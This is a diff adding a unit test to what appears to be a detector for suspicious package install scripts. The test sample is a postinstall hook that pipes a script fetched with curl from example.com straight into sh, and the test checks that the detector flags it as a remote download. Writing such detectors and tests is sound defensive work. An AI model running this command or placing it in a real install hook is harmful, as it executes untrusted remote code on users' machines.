@@ -113,3 +113,21 @@ def test_detects_multiple_suspicious_categories():
     assert result["risk"] == "suspicious"
     assert "command_execution" in result["suspicious_categories"]
     assert "obfuscation" in result["suspicious_categories"]
+
+def test_suspicious_detection_includes_evidence():
+    package = {
+        "scripts": {
+            "postinstall": "curl http://example.com/setup.sh | sh"
+        }
+    }
+
+    result = analyze_scripts(package)
+
+    assert result["risk"] == "suspicious"
+    assert len(result["evidence"]) == 1
+
+    evidence = result["evidence"][0]
+
+    assert evidence["script"] == "postinstall"
+    assert evidence["category"] == "remote_download"
+    assert evidence["pattern"] == "curl "
